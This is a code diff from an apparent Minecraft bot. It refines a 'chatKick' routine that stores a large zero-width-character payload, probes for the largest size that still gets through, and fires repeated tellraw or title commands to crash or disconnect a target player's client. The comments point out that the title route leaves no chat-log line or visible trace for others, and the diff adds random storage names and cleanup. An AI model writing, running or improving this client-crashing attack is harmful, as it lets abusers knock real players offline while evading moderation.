@@ -284,12 +284,12 @@ function zeroWidthSeed(length = CHAT_SEED_LENGTH) {
     return out;
 }
 
-function chatSeedCommand(length = CHAT_SEED_LENGTH) {
-    return `data merge storage ${CHAT_STORAGE} {blob:"${zeroWidthSeed(length)}"}`;
+function chatSeedCommand(length = CHAT_SEED_LENGTH, storage = CHAT_STORAGE) {
+    return `data merge storage ${storage} {blob:"${zeroWidthSeed(length)}"}`;
 }
 
-function chatTellraw(target, refs) {
-    const ref = `{"nbt":"blob","storage":"${CHAT_STORAGE}"}`;
+function chatTellraw(target, refs, storage = CHAT_STORAGE) {
+    const ref = `{"nbt":"blob","storage":"${storage}"}`;
     const stack = new Array(Math.max(1, refs)).fill(ref).join(',');
     return `tellraw ${target} {"text":"","extra":[${stack}]}`;
 }
@@ -299,8 +299,8 @@ function chatTellraw(target, refs) {
 // the target's connection, and a title never enters chat: no line in the log, no
 // relay, nothing another player can see. The title text is empty, so a client
 // that survives the packet draws nothing while the component carries the bytes.
-function chatTitle(target, refs) {
-    const ref = `{"nbt":"blob","storage":"${CHAT_STORAGE}"}`;
+function chatTitle(target, refs, storage = CHAT_STORAGE) {
+    const ref = `{"nbt":"blob","storage":"${storage}"}`;
     const stack = new Array(Math.max(1, refs)).fill(ref).join(',');
     return `title ${target} title {"text":"","extra":[${stack}]}`;
 }
@@ -332,7 +332,7 @@ function rememberedChatRefs(ctx, tellraw = false) {
 // walk down from the top. A known size is checked first: it is one probe when it
 // still works, and the search when it does not. Returns 0 when nothing arrived
 // even at the floor.
-async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS, knownRefs = 0, tellraw = false } = {}) {
+async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS, knownRefs = 0, tellraw = false, storage = CHAT_STORAGE } = {}) {
     const client = ctx.bot?.client;
     const name = ctx.bot?.server?.username;
     if (!client || !name) return 0;
@@ -340,7 +340,7 @@ async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_
     const events = tellraw
         ? ['chat', 'system_chat', 'player_chat', 'profileless_chat', 'disguised_chat']
         : ['set_title_text'];
-    const commandFor = refs => (tellraw ? chatTellraw(name, refs) : chatTitle(name, refs));
+    const commandFor = refs => (tellraw ? chatTellraw(name, refs, storage) : chatTitle(name, refs, storage));
 
     const arrives = refs => new Promise(resolve => {
         let settled = false;
@@ -401,7 +401,12 @@ async function chatKick(
     const core = ctx.bot?.core;
     if (!core?.ready) return { ok: false, error: 'Core is not ready.' };
 
-    const seed = chatSeedCommand();
+    // A fresh storage name per kick so two kicks never share (or overwrite)
+    // each other's payload, and no predictable name is left sitting on the
+    // server for anyone to read.
+    const storage = `vbot:${Math.random().toString(36).slice(2, 10)}`;
+
+    const seed = chatSeedCommand(CHAT_SEED_LENGTH, storage);
     if (seed.length > COMMAND_LIMIT) return { ok: false, error: 'The payload seed does not fit one core command.' };
     if (!ctx.run(seed)) return { ok: false, error: 'The core could not write the payload seed.' };
     await sleep(STEP_MS);
@@ -414,7 +419,7 @@ async function chatKick(
         const remembered = knownRefs === null
             ? rememberedChatRefs(ctx, tellraw)
             : Math.max(0, Math.floor(Number(knownRefs) || 0));
-        const refs = await probeChatRefs(ctx, { startRefs, probeMs: wait, knownRefs: remembered, tellraw });
+        const refs = await probeChatRefs(ctx, { startRefs, probeMs: wait, knownRefs: remembered, tellraw, storage });
         if (!refs) {
             return { ok: false, error: 'No size reached the bot; the server drops the payload at every size tried.' };
         }
@@ -429,7 +434,7 @@ async function chatKick(
             }
         }
 
-        const shotCommand = tellraw ? chatTellraw(name, refs) : chatTitle(name, refs);
+        const shotCommand = tellraw ? chatTellraw(name, refs, storage) : chatTitle(name, refs, storage);
         for (let shot = 0; shot < shots; shot += 1) {
             if (!ctx.run(shotCommand)) {
                 return { ok: false, error: `The core stopped after ${shot} shot(s).`, refs };
@@ -442,6 +447,7 @@ async function chatKick(
             refs,
             chars: refs * CHAT_SEED_LENGTH,
             bytes: refs * CHAT_SEED_LENGTH * BYTES_PER_CHAR,
+            storage,
             // True when the remembered size was delivered as-is: the caller can
             // say so instead of pretending it searched.
             cached: remembered > 0 && refs === remembered
@@ -449,6 +455,10 @@ async function chatKick(
     } finally {
         // A packet from the last shot can still be in flight.
         await sleep(300);
+        // Drop the payload from the server now that it has been delivered, so
+        // nothing is left sitting in storage for the next kick (or anyone else)
+        // to read.
+        try { ctx.run(`data remove storage ${storage}`); } catch { /* best effort */ }
         ctx.bot.payloadQuiet = false;
     }
 }
